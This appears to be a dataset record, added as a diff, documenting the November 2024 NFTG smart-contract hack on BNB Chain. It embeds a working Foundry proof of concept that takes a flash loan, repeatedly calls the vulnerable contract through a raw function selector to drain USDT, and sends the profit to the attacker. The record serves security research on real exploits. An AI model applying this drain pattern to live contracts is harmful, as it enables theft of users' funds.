@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20241101_nftg",
+  "slug": "nftg_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "NFTG",
+  "attack_date": "2024-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x5fbbb391d54f4fb1d1cf18310c93d400bc80042e",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 10k USD\n// Attacker : https://bscscan.com/address/0x5af00b07a55f55775e4d99249dc7d81f5bc14c22\n// Attack Contract : https://bscscan.com/address/0x6def9e4a6bb9c3bfe0648a11d3fff14447079e78\n// Vulnerable Contract : https://bscscan.com/address/0x5fbbb391d54f4fb1d1cf18310c93d400bc80042e\n// Attack Tx : https://bscscan.com/tx/0xbd330fd17d0f825042474843a223547132a49abb0746a7e762a0b15cf4bd28f6\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x5fbbb391d54f4fb1d1cf18310c93d400bc80042e\n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1861430745572745245\n// Twitter Guy : https://x.com/TenArmorAlert/status/1861430745572745245\n// Hacking God : N/A\n\naddress constant BEP20USDT = 0x55d398326f99059fF775485246999027B3197955;\naddress constant DPP = 0x6098A5638d8D7e9Ed2f952d35B2b67c34EC6B476;\naddress constant addr1 = 0x5fbBb391d54f4FB1d1CF18310c93d400BC80042E;\naddress constant attacker = 0x5af00B07a55F55775e4d99249DC7d81F5bc14c22;\naddress constant addr2 = 0x6deF9e4a6bb9C3bfE0648A11D3FfF14447079e78;\n\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 44348366);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", IERC20(0x55d398326f99059fF775485246999027B3197955).balanceOf(attacker), 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        attC.transfer();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", IERC20(0x55d398326f99059fF775485246999027B3197955).balanceOf(attacker), 18);\n    }\n}\n\n// 0x6deF9e4a6bb9C3bfE0648A11D3FfF14447079e78\ncontract AttackerC {\n    function transfer() public {\n        IBEP20USDT(BEP20USDT).approve(addr1, type(uint256).max);\n        IDPP(DPP).flashLoan(0, 8255555 * 10**14, address(this), hex\"3078\");\n    }\n\n    function DPPFlashLoanCall(address /*sender*/, uint256 /*baseAmount*/, uint256 /*quoteAmount*/, bytes calldata /*data*/) external {\n        for (uint256 idx = 0; idx < 11; idx++) {\n            IBEP20USDT(BEP20USDT).transfer(addr1, (idx * 10**13) + (11 * 10**13));\n            (bool s, ) = addr1.call(abi.encodeWithSelector(bytes4(0x85d07203), 2125 * 10**13 * 3600, address(this)));\n            require(s, \"call failed\");\n        }\n        IBEP20USDT(BEP20USDT).transfer(DPP, 8255555 * 10**14);\n        uint256 bal = IBEP20USDT(BEP20USDT).balanceOf(address(this));\n        IBEP20USDT(BEP20USDT).transfer(attacker, bal);\n    }\n}\n\ninterface IBEP20USDT {\n\tfunction approve(address, uint256) external returns (bool);\n\tfunction balanceOf(address) external returns (uint256);\n\tfunction transfer(address, uint256) external returns (bool); \n}\ninterface IDPP {\n\tfunction flashLoan(uint256, uint256, address, bytes calldata) external; \n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-11/NFTG_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1861430745572745245"
+    ]
+  }
+}
